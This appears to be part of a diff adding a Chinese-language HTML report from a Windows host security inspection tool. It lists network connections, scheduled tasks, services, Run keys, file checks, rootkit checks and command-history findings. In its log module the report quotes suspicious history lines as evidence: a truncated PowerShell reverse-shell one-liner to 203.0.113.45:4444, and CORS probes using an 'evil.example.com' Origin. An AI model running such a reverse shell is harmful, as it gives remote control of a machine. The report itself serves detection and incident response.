+tcp  10.10.10.128         :45918  -&gt; 115.190.118.14              :443    PID=3636   wpscloudsvr  
+tcp  10.10.10.128         :45917  -&gt; 221.204.61.41               :80     PID=3636   wpscloudsvr  
+tcp  10.10.10.128         :41869  -&gt; 116.128.171.214             :443    PID=13260  WeChatAppEx  C:\Users\demo\AppData\Roaming\Tencent\xwechat\xplugin\plugins\RadiumWMPF\16771\extracted\...
+tcp  10.10.10.128         :41067  -&gt; 101.71.7.71                 :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe
+tcp  10.10.10.128         :41062  -&gt; 202.6.202.54                :80     PID=17296  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :37313  -&gt; 116.130.220.13              :443    PID=29892  WXWorkWeb  C:\Users\demo\AppData\Roaming\Tencent\WXWork\cef\5.0.83.5526\cef\WXWorkWeb.exe
+tcp  10.10.10.128         :33514  -&gt; 42.186.111.153              :443    PID=34236  GameViewerServer  
+tcp  10.10.10.128         :33496  -&gt; 52.110.15.84                :443    PID=34040  StartMenuExperienceHost  C:\Windows\SystemApps\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\StartMenuExp...
+tcp  10.10.10.128         :31670  -&gt; 221.204.42.163              :443    PID=29720  DoubaoWork  D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe
+tcp  10.10.10.128         :28572  -&gt; 221.204.93.30               :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe
+tcp  10.10.10.128         :28571  -&gt; 221.204.93.18               :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe
+tcp  10.10.10.128         :28570  -&gt; 221.204.93.30               :443    PID=5168   GameViewer  D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\bin\GameViewer.exe</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-PER">
+    <div class="module-head">
+      <span class="mod-chip">PER</span>
+      <h3>持久化与启动项</h3>
+      <span class="mod-sub">本模块共 5 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini i">提示 5</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-INFO" id="f-PER-001" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">PER-001</span>
+          <span class="f-title">启用的非微软计划任务概况（共 15 个）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>[任务] \OneDrive Per-Machine Standalone Update Task  State=Ready  Author=Microsoft Corporation
+  Execute: C:\Program Files\Microsoft OneDrive\OneDriveStandaloneUpdater.exe
+[任务] \OneDrive Reporting Task-S-1-5-21-2283051488-2084827794-3833277713-1001  State=Ready  Author=Microsoft Corporation
+  Execute: C:\Program Files\Microsoft OneDrive\OneDriveStandaloneUpdater.exe /reporting
+[任务] \OneDrive Startup Task-S-1-5-21-2283051488-2084827794-3833277713-1001  State=Ready  Author=Microsoft Corporation
+  Execute: C:\Program Files\Microsoft OneDrive\26.213.1101.0009\OneDriveLauncher.exe /startInstances
+[任务] \PlatformExperiencesHelper_Daily  State=Ready  Author=
+  Execute: C:\Program Files (x86)\Microsoft\Edge\Application\PlatformExperiencesHelper\platform_experiences_helper.exe
+[任务] \PlatformExperiencesHelper_Metrics  State=Ready  Author=
+  Execute: C:\Program Files (x86)\Microsoft\Edge\Application\PlatformExperiencesHelper\platform_experiences_helper.exe --edge-upload-metrics
+[任务] \PlatformExperiencesHelper_OnUnlock  State=Ready  Author=
+  Execute: C:\Program Files (x86)\Microsoft\Edge\Application\PlatformExperiencesHelper\platform_experiences_helper.exe
+[任务] \WPSOffice_Init  State=Ready  Author=Administrator
+  Execute: &quot;C:\Program Files (x86)\WPS Office\\ksolaunch.exe&quot; /koemstartup
+[任务] \WpsUpdateLogonTask_demo  State=Ready  Author=demo
+  Execute: C:\Program Files (x86)\WPS Office\ksolaunch.exe /wpsupdate -from=task -source=task
+[任务] \WpsUpdateTask_demo  State=Ready  Author=demo
+  Execute: C:\Program Files (x86)\WPS Office\ksolaunch.exe /wpsupdate -from=task -source=task
+[任务] \WpsWakeWnsLogonTask  State=Ready  Author=demo
+  Execute: &quot;C:\Program Files (x86)\WPS Office\\ksolaunch.exe&quot; Run addons/kpluginwrapper/kpluginwrapper.dll run_plugin -plugin_name=kmessagepushcenter -dll_name=kmessagepushcenter wake_wns
+[任务] \GoogleUserPEH\RunPlatformExperienceHelperOnUnlock  State=Ready  Author=DEMO-PC\demo
+  Execute: &quot;C:\Program Files\Google\Chrome\Application\PlatformExperienceHelper\platform_experience_helper.exe&quot;
+[任务] \GoogleUserPEH\RunPlatformExperienceHelper_Daily  State=Ready  Author=DEMO-PC\demo
+  Execute: &quot;C:\Program Files\Google\Chrome\Application\PlatformExperienceHelper\platform_experience_helper.exe&quot;
+[任务] \GoogleUserPEH\RunPlatformExperienceHelper_Metrics  State=Ready  Author=DEMO-PC\demo
+  Execute: &quot;C:\Program Files\Google\Chrome\Application\PlatformExperienceHelper\platform_experience_helper.exe&quot; --chrome-upload-metrics
+[任务] \Mozilla\Firefox Default Browser Agent 308046B0AF4A39CB  State=Ready  Author=Mozilla
+  Execute: C:\Program Files\Mozilla Firefox\default-browser-agent.exe do-task &quot;308046B0AF4A39CB&quot;
+[任务] \QuarkUpdaterUser\QuarkUpdater\QuarkUpdaterTaskUser1.0.0.23{140A6DF5-5748-44ED-A023-0DC74ACF0958}  State=Ready  Author=DEMO-PC\demo
+  Execute: &quot;C:\Users\demo\AppData\Local\QuarkUpdater\QuarkUpdater\1.0.0.23\updater.exe&quot; --wake --enable-logging --vmodule=*/components/winhttp/*=1,*/components/update_client/*=2,*/chrome/updater/*=2,*/chrome/updater/quark/*=2,*/quark/utils/*=2</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-PER-002" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">PER-002</span>
+          <span class="f-title">自动启动服务概况（非 svchost 托管服务共 54 条）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>3987                       Auto       State=Stopped  Path=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\3987.exe &quot;-r&quot;
+AIService                  Auto       State=Running  Path=&quot;C:\Program Files\MI\AIService\1.3.0.179\AIService.exe&quot;
+aTrustService              Auto       State=Running  Path=&quot;C:\Program Files (x86)\Sangfor\aTrust\aTrustAgent\aTrustAgent.exe&quot;
+CameraRedirectService      Auto       State=Running  Path=D:\Environments\Shanhang\Workspace\cameraservice.exe
+clash_verge_service        Auto       State=Running  Path=D:\Safesoft\Clash\ClashVerge1\clash\resources\clash-verge-service.exe
+ClickToRunSvc              Auto       State=Running  Path=&quot;C:\Program Files\Common Files\Microsoft Shared\ClickToRun\OfficeClickToRun.exe&quot; /service
+ComService                 Auto       State=Running  Path=D:\Environments\Shanhang\Workspace\Device Redirect\ComService64.exe
+DolbyDAXAPI                Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\dax3_swc_aposvc.inf_amd64_f99162a78d742d5a\DAX3API.exe
+dptftcs                    Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\dtt_sw.inf_amd64_73306b9a106e9157\ipfsvc.exe
+eaio_service               Auto       State=Running  Path=&quot;C:/Program Files/Sangfor/EAIO/eaio_service.exe&quot;
+edgeupdate                 Auto       State=Stopped  Path=&quot;C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe&quot; /svc
+GameViewerService          Auto       State=Running  Path=&quot;D:\xiaomiSoftstore\uuyc\uuyc\GameViewer\GameViewerService.exe&quot; --service
+GoogleUpdaterInternalService159.0.8140.0 Auto       State=Stopped  Path=&quot;C:\Program Files (x86)\Google\GoogleUpdater\159.0.8140.0\updater.exe&quot; --system --windows-service --service=update-internal
+GoogleUpdaterService159.0.8140.0 Auto       State=Stopped  Path=&quot;C:\Program Files (x86)\Google\GoogleUpdater\159.0.8140.0\updater.exe&quot; --system --windows-service --service=update
+gupdate                    Auto       State=Stopped  Path=&quot;C:\Program Files (x86)\Google\Update\GoogleUpdate.exe&quot; /svc
+igccservice                Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\igcc_dch.inf_amd64_1ce07a7b0899010a\OneApp.IGCC.WinService.exe
+IngressMgr                 Auto       State=Running  Path=&quot;C:\Program Files\Sangfor\Ingress3.0.0\IngressMgr.exe&quot;
+Intel(R) Platform License Manager Service Auto       State=Stopped  Path=C:\Windows\System32\DriverStore\FileRepository\iclsclient.inf_amd64_c25dbc60ad3b371a\lib\PlatformLicenseManagerService.exe
+IntelAudioService          Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\intcoed.inf_amd64_3f27c0e4d2852503\AS\IAS\IntelAudioService.exe
+IntelDisplayUMService      Auto       State=Stopped  Path=C:\Windows\System32\DriverStore\FileRepository\iigd_dch.inf_amd64_bb9ddb7ffdf3c63f\IntelDisplayUMService.exe
+ipfsvc                     Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\ipf_cpu.inf_amd64_049e38a37c46edc4\ipf_uf.exe
+iProtectSvc                Auto       State=Running  Path=C:\Program Files (x86)\Cloud Core\iProtect\iProtectSvc.exe
+ListaryServiceV2           Auto       State=Running  Path=&quot;C:\Program Files\Listary\Listary.Service.exe&quot;
+LptService                 Auto       State=Running  Path=D:\Environments\Shanhang\Workspace\Device Redirect\LptService.exe
+MDCoreSvc                  Auto       State=Running  Path=&quot;C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26110.10-0\MpDefenderCoreService.exe&quot;
+MiDeviceService            Auto       State=Running  Path=&quot;C:\Program Files (x86)\Timi Personal Computing\MiService\4.0.0.32\MiDeviceService\MiDeviceService.exe&quot;
+MiService                  Auto       State=Running  Path=&quot;C:\Program Files (x86)\Timi Personal Computing\MiService\4.0.0.32\MiService.exe&quot;
+nac_monitor                Auto       State=Running  Path=&quot;C:\Program Files\Sangfor\NAC\bin\nac_monitor.exe&quot;
+OfficePLUS Service         Auto       State=Running  Path=C:\Program
+...(内容过长已截断，完整内容见 evidence 目录)</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-PER-003" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">PER-003</span>
+          <span class="f-title">注册表 Run/RunOnce 启动项清单（共 10 条）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>[HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] SecurityHealth = C:\Windows\system32\SecurityHealthSystray.exe
+[HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] RtkAudUService = &quot;C:\Windows\System32\DriverStore\FileRepository\realtekservice.inf_amd64_dc5b44efb3250e04\RtkAudUService64.exe&quot; -background
+[HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Run] WPSPhotoPreInstallSetApp = &quot;C:\Program Files (x86)\WPS Office\12.1.0.16704\office6\photolaunch.exe&quot; /photo /setverifyopenflag
+[HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Run] vmware-tray.exe = &quot;D:\xiaomiSoftstore\vmware\vmware\vmware-tray.exe&quot;
+[HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Run] iSignExecutor = &quot;C:\Program Files (x86)\Cloud Core\iProtect\iSignExecutor.exe&quot; -silence
+[HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] OneDrive = &quot;C:\Program Files\Microsoft OneDrive\OneDrive.exe&quot; /background
+[HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] BaiduYunDetect = &quot;D:\xiaomiSoftstore\Baiduwangpan\wangpan\BaiduNetdisk\YunDetectService.exe&quot;
+[HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] UWST_Agent = &quot;C:\Users\demo\AppData\Local\UWST\UWSTService.exe&quot; service
+[HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] QuarkUpdaterTaskUser1.0.0.23 = &quot;C:\Users\demo\AppData\Local\QuarkUpdater\QuarkUpdater\1.0.0.23\updater.exe&quot; --wake --enable-logging --vmodule=*/components/winhttp/*=1,*/components/update_client/*=2,*/chrome/updater/*=2,*/chrome/updater/quark/*=2,*/quark/utils/*=2
+[HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] MicrosoftEdgeAutoLaunch_7F4B0EEE43EB9256B8E86F89BED6FE8E = &quot;C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe&quot; --no-startup-window --win-session-start</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-PER-004" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">PER-004</span>
+          <span class="f-title">启动文件夹与 Winlogon 配置清单</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>
+Winlogon\Shell     = explorer.exe
+Winlogon\Userinit  = C:\Windows\system32\userinit.exe,
+Winlogon\Taskman   = 
+Winlogon\Notify    = （无）</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-PER-005" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">PER-005</span>
+          <span class="f-title">未发现 WMI 永久事件订阅</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>root\Subscription 命名空间中 EventFilter / EventConsumer / Binding 均为空。</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-FILE">
+    <div class="module-head">
+      <span class="mod-chip">FILE</span>
+      <h3>文件与 Web 安全</h3>
+      <span class="mod-sub">本模块共 7 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini m">中危 2</span>
+        <span class="mini l">低危 1</span>
+        <span class="mini i">提示 4</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-MEDIUM" id="f-FILE-002" data-sev="MEDIUM">
+        <div class="f-head">
+          <span class="badge b-med">中危</span>
+          <span class="f-id">FILE-002</span>
+          <span class="f-title">System32 目录存在非微软签名的有效签名可执行文件</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>NpcapHelper.exe  Signer=CN=Nmap Software LLC, O=Nmap Software LLC, L=Beaverton, S=Oregon, C=US, SERIALNUMBER=6397588, OID.2.5.4.15=Private Organ...
+WlanHelper.exe  Signer=CN=Nmap Software LLC, O=Nmap Software LLC, L=Beaverton, S=Oregon, C=US, SERIALNUMBER=6397588, OID.2.5.4.15=Private Organ...</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>第三方程序安装到 System32 可能为正常软件（如虚拟化/安全组件），也可能是攻击者投放的工具；请逐一核实来源、签名主体与安装记录。</p></div>
+        </div></article>
+      <article class="finding sev-MEDIUM" id="f-FILE-004" data-sev="MEDIUM">
+        <div class="f-head">
+          <span class="badge b-med">中危</span>
+          <span class="f-id">FILE-004</span>
+          <span class="f-title">临时/下载目录发现 8 个需关注的可执行文件或脚本（另有 34 个微软有效签名的安装程序/系统组件已自动忽略）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>2026-12-16 13:38       14395  C:\Users\demo\AppData\Local\Temp\xxrefd1n.g10\PrecheckTools\Microsoft.VisualStudio.Setup.TestPowerShell.ps1
+2026-12-16 12:26       14395  C:\Users\demo\AppData\Local\Temp\sivzn0rb.3z2\PrecheckTools\Microsoft.VisualStudio.Setup.TestPowerShell.ps1
+2026-12-15 09:36   397565112  C:\Users\demo\AppData\Local\Temp\demo-app-1\DemoApp-Setup-1.exe
+2026-12-15 09:27   280364672  C:\Users\demo\AppData\Local\Temp\demo-app-2\DemoApp-Setup-2.exe
+2026-12-15 09:24        1736  C:\Users\demo\AppData\Local\Temp\app-detect.ps1
+2026-12-15 09:23   469805736  C:\Users\demo\AppData\Local\Temp\demo-app-3\DemoApp-Setup-3.exe
+2026-11-10 22:46       26788  C:\Users\demo\AppData\Local\Temp\eu3ijwxq\Microsoft.VisualCpp.Redist.14.Latest.13DFD48D06D7F5C679CC\VCRedistInstall.ps1
+2026-11-10 22:46       26788  C:\Users\demo\AppData\Local\Temp\eu3ijwxq\Microsoft.VisualCpp.Redist.14.Latest.A5F599D13C4529450E8C\VCRedistInstall.ps1</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>临时目录出现未签名/第三方签名的可执行文件或脚本可能是正常安装程序残留，也可能是恶意样本落地；请对照文件时间、业务操作与数字签名逐一核实，陌生文件请提取样本后清理。</p></div>
+        </div></article>
+      <article class="finding sev-LOW" id="f-FILE-001" data-sev="LOW">
+        <div class="f-head">
+          <span class="badge b-low">低危</span>
+          <span class="f-id">FILE-001</span>
+          <span class="f-title">关键系统/公共目录近 7 天存在 240 个变更文件</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>2026-12-16 17:06      696034  C:\Windows\System32\perfh009.dat
+2026-12-16 17:06      138850  C:\Windows\System32\perfc009.dat
+2026-12-16 17:06      399664  C:\Windows\System32\prfh0804.dat
+2026-12-16 17:06      133000  C:\Windows\System32\prfc0804.dat
+2026-12-16 17:06     1370470  C:\Windows\System32\PerfStringBackup.INI
+2026-12-16 16:59       13286  C:\Windows\System32\5E37410B-D6F1-471D-AE27-563CEAC0D6B2
+2026-12-11 21:39      581880  C:\Windows\System32\FNTCACHE.DAT
+2026-12-11 20:00   237720272  C:\Windows\System32\MRT.exe
+2026-12-11 19:53       86016  C:\Windows\System32\TransliterationRanker.dll
+2026-12-11 19:53      176128  C:\Windows\System32\VocabRoamingHandler.dll
+2026-12-11 19:53      319488  C:\Windows\System32\MtfDecoder.dll
+2026-12-11 19:53      114688  C:\Windows\System32\RuleBasedDS.dll
+2026-12-11 19:53     1564672  C:\Windows\System32\AutoCatHost.exe
+2026-12-11 19:53       98304  C:\Windows\System32\jpninputrouter.dll
+2026-12-11 19:53      299008  C:\Windows\System32\jpnranker.dll
+2026-12-11 19:53       78464  C:\Windows\System32\SfSEnclave.dll
+2026-12-11 19:53      856064  C:\Windows\System32\WSAIFabricHost.dll
+2026-12-11 19:53      139264  C:\Windows\System32\chxranker.dll</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>系统目录近期变更可能来自 Windows 更新、软件安装或入侵植入；请结合补丁/变更记录核实，重点关注 System32/drivers 下的新增驱动、异常可执行文件与脚本。</p></div>
+        </div></article>
+      <article class="finding sev-INFO" id="f-FILE-003" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">FILE-003</span>
+          <span class="f-title">System32 可执行文件签名校验完成（有效 603 / 异常 0）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>校验目录：C:\Windows\System32
+文件总数：603，已校验：603，签名有效：603，异常：0，非微软签名：2</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-FILE-005" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">FILE-005</span>
+          <span class="f-title">未发现异常隐藏/系统属性文件</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>扫描目录：C:\; C:\Windows\; C:\Windows\Temp; C:\Users\demo\AppData\Local\Temp; C:\Users\Public</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-FILE-006" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">FILE-006</span>
+          <span class="f-title">关键目录与敏感文件 ACL 权限检查通过</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>OK    C:\Windows
+OK    C:\Windows\System32
+OK    C:\Windows\System32\drivers\etc\hosts</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-FILE-007" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">FILE-007</span>
+          <span class="f-title">未发现异常 NTFS 备用数据流</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>扫描文件 307 个，未发现非 Zone.Identifier 的命名数据流。</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-RTK">
+    <div class="module-head">
+      <span class="mod-chip">RTK</span>
+      <h3>Rootkit 与隐藏痕迹</h3>
+      <span class="mod-sub">本模块共 3 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini i">提示 3</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-INFO" id="f-RTK-001" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">RTK-001</span>
+          <span class="f-title">未发现 IFEO 映像劫持</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>已检查 IFEO 子键数：110，未发现 Debugger 或 SilentProcessExit\MonitorProcess 配置。</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-RTK-002" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">RTK-002</span>
+          <span class="f-title">进程列表交叉比对未发现隐藏进程</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>两轮比对：tasklist 与 Get-CimInstance Win32_Process 的 PID 列表一致（排除系统空闲/System 进程，动态短生命周期进程除外）。
+两轮 tasklist PID 数分别约 408 / 408。</pre>
+        </div></article>
+      <article class="finding sev-INFO" id="f-RTK-003" data-sev="INFO">
+        <div class="f-head">
+          <span class="badge b-info">提示</span>
+          <span class="f-id">RTK-003</span>
+          <span class="f-title">drivers 目录未发现 Rootkit 特征命名文件</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>已检查目录：C:\Windows\System32\drivers，未命中 rootkit/keylog/hook/tdl 等特征命名。
+driverquery /v 输出已保存至证据文件。</pre>
+        </div></article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下该模块暂无匹配项。</div>
+    </div></section>
+  <section class="module" id="mod-LOG">
+    <div class="module-head">
+      <span class="mod-chip">LOG</span>
+      <h3>日志与命令历史</h3>
+      <span class="mod-sub">本模块共 5 条发现项</span>
+      <div class="mod-badges">
+        <span class="mini m">中危 2</span>
+        <span class="mini l">低危 1</span>
+        <span class="mini i">提示 2</span>
+      </div>
+    </div><div class="mod-body">
+      <article class="finding sev-MEDIUM" id="f-LOG-004" data-sev="MEDIUM">
+        <div class="f-head">
+          <span class="badge b-med">中危</span>
+          <span class="f-id">LOG-004</span>
+          <span class="f-title">命令历史命中可疑特征：下载执行</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第321行: demo-shell &#39;powershell -Command &quot;Invoke-WebRequest -Uri &#39;&#39;http://localhost:9222/json/list&#39;&#39; -Method GET | ConvertFrom-Json | Select-Object title, url, id, webSocketDebuggerUrl | Format-List&quot;&#39;
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第324行: demo-shell &#39;powershell -Command &quot;try { $response = Invoke-WebRequest -Uri &#39;&#39;http://localhost:9222/json/list&#39;&#39; -Method GET; Write-Host &#39;&#39;Response received:&#39;&#39;; $response.Content } catch { Write-Host &#39;&#39;Error:&#39;&#39; $_.Exception.Message }&quot;&#39;
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第376行: curl http://127.0.0.1:9222/json/version
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第707行: curl https://proxy.example.com
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1041行: demo-shell &#39;try { $r = Invoke-WebRequest -Uri &quot;http://127.0.0.1:9137&quot; -TimeoutSec 5 -UseBasicParsing; Write-Host &quot;鏈嶅姟姝ｅ父: $($r.StatusCode)&quot; } catch { Write-Host &quot;鏈嶅姟鏈氨缁? $_&quot; }&#39;
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1043行: demo-shell &#39;try { $r = Invoke-WebRequest -Uri &quot;http://127.0.0.1:9137&quot; -TimeoutSec 5 -UseBasicParsing; Write-Host &quot;鏈嶅姟姝ｅ父: $($r.StatusCode)&quot; } catch { Write-Host &quot;鏈嶅姟鏈氨缁? $_&quot; }; Write-Host &quot;---&quot;; Get-Process demo-tool -ErrorAction SilentlyContinue | Select-Ob...
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1843行: demo-shell &#39;curl -sk -I -H &quot;Origin: https://evil.example.com&quot; &quot;https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&amp;project=production&amp;platform=ANDROID&amp;sdk_version=0.6.3&quot;&#39;
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1850行: demo-shell &#39;curl -sk -I -H &quot;Origin: null&quot; &quot;https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&amp;project=production&amp;platform=ANDROID&amp;sdk_version=0.6.3&quot;&#39;
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1857行: demo-shell &#39;curl -sk -I -H &quot;Origin: https://evil.example.com&quot; &quot;https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&amp;project=production&amp;platform=ANDROID&amp;sdk_version=0.6.3&quot; 2&gt;&amp;1&#39;
+[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第1864行: demo-shell &#39;curl -sk -I -H &quot;Origin: https://evil.example.com&quot; &quot;https://demo.example.com/sf/api/v2/sfo/user_popup_configs?distinct_id=100000000001&amp;project=production&amp;platform=ANDROID&amp;sdk_version=0.6.3&quot; &gt; cors_test1.txt 2&gt;&amp;1&#39;</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>请核实相关命令是否为授权运维或渗透测试操作；若非授权，结合时间线排查对应时段登录账号、进程与网络行为，并确认是否已清除植入物。</p></div>
+        </div></article>
+      <article class="finding sev-MEDIUM" id="f-LOG-005" data-sev="MEDIUM">
+        <div class="f-head">
+          <span class="badge b-med">中危</span>
+          <span class="f-id">LOG-005</span>
+          <span class="f-title">命令历史命中可疑特征：编码执行</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>[C:\Users\demo\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt] 第2912行: powershell powershell -nop -c &quot;$client = New-Object System.Net.Sockets.TCPClient(&#39;203.0.113.45&#39;,4444);$stream = $client.GetStream();$reader = New-Object System.IO.StreamReader($stream);$writer = New-Object System.IO.StreamWriter($stream);$writer.Write(&#39;PS &#39;...</pre>
+          <div class="advice"><div class="f-label">处置建议 / ADVICE</div><p>请核实相关命令是否为授权运维或渗透测试操作；若非授权，结合时间线排查对应时段登录账号、进程与网络行为，并确认是否已清除植入物。</p></div>
+        </div></article>
+      <article class="finding sev-LOW" id="f-LOG-001" data-sev="LOW">
+        <div class="f-head">
+          <span class="badge b-low">低危</span>
+          <span class="f-id">LOG-001</span>
+          <span class="f-title">近期存在服务安装记录（事件 7045，共 19 条）</span>
+        </div><div class="f-body">
+          <div class="f-label">证据 / EVIDENCE</div>
+          <pre>2026-12-17 08:47:50  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+2026-12-17 08:47:49  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys
+2026-12-16 17:01:35  Service=QQPCMgr Selfreparing Service  Start=自动启动  Account=LocalSystem  Image=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\3987.exe &quot;-r&quot;
+2026-12-16 17:00:01  Service=UUYCInput Mouse Filter Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinputmf.inf_amd64_37e3d84e4c55fddc\uuycinputmf.sys
+2026-12-16 16:59:59  Service=UUYCInput HID Service  Start=按需启动  Account=  Image=\SystemRoot\System32\DriverStore\FileRepository\uuycinput.inf_amd64_97bbcd9c54d34fc0\uuycinput.sys
+2026-12-16 16:59:55  Service=TcHardWare  Start=按需启动  Account=  Image=D:\xiaomiSoftstore\tencentGuanjia\QQPCMgr\17.8.27803.206\QQPCHW-x64_ev.sys
